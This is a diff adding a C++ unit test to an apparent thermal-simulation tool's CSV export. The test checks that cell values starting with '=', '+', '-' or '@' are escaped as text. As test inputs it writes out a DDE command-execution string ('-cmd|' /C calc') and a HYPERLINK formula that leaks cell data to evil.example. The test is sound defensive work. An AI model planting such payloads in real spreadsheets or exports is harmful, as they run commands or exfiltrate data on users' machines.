@@ -1240,6 +1240,52 @@ int main() {
     check(!noBom.empty() && noBom[0] == '#', "sources: bom=false starts with '#'");
   }
 
+  // ---- E17 1C.7 (X1): user text that starts like a formula is a text cell; numbers keep '-' --
+  {
+    cryo::PlateSimResult inj;
+    inj.Tmax = 200.0;  // -73.15 C: a negative number, written as csvNumber writes it
+    inj.TmaxLocation = {0.0, 0.0, 0.0};
+    inj.TbaseAvg = 200.0;
+    inj.warnings = {{"LOAD_FOOTPRINT_QUANTIZED", cryo::WarningSeverity::Info, "-cmd|' /C calc'"}};
+    cryo::ContactSourceResult c;
+    c.label = "=HYPERLINK(\"http://evil.example/?\"&A1,\"click\")";
+    c.TbaseAvg = 200.0;
+    c.appliedPower = -5.0;
+    c.junctionTemp = 210.0;
+    c.junctionTempPeak = 215.0;
+    inj.contactSources = std::vector<cryo::ContactSourceResult>{c};
+    cryo::SourceBodyResult b;
+    b.id = "@body";
+    b.appliedPower = 1.0;
+    b.cellCount = 0;
+    inj.sourceBodies = std::vector<cryo::SourceBodyResult>{b};
+    cryo::LoadPlacementResult lp;
+    lp.key = "+key";
+    lp.kind = "region";
+    lp.appliedPower = 1.0;
+    lp.cellCount = 1;
+    lp.landedArea = 1.0e-6;
+    lp.fluxDensity = 1.0e4;
+    lp.depthSpanCells = 1;
+    inj.loadPlacements = std::vector<cryo::LoadPlacementResult>{lp};
+
+    const std::vector<std::string> src = body(cryostudio::plateSourcesCsv(inj, nullptr, stamp));
+    check(at(src, 1) == "contact,\"'=HYPERLINK(\"\"http://evil.example/?\"\"&A1,\"\"click\"\")\",-5,,"
+                        "-73.149999999999977,-63.149999999999977,-58.149999999999977,,,0,,,,,",
+          "formula: the contact label is a quoted text cell, negative numbers unchanged: " +
+              at(src, 1));
+    check(at(src, 2) == "body,'@body,1,0,,,,,,,,,,,not placed",
+          "formula: a body id that starts with @ is text: " + at(src, 2));
+    check(at(src, 3) == "placement,'+key (region),1,1,,,,,,,,1,1,1,",
+          "formula: a placement key that starts with + is text: " + at(src, 3));
+
+    const std::vector<std::string> sum = body(cryostudio::plateSummaryCsv(inj, stamp));
+    check(findRow(sum, "plate,T_max,") == "plate,T_max,-73.149999999999977,C,",
+          "formula: a negative summary value keeps its sign, no quote");
+    check(findRow(sum, "warning,") == "warning,LOAD_FOOTPRINT_QUANTIZED,info,,'-cmd|' /C calc'",
+          "formula: a warning note that starts with - is text: " + findRow(sum, "warning,"));
+  }
+
   // ---- channels: plate_summary rows and plate_channel_march --------------------------------
   {
     cryo::PlateChannelsResult ch;
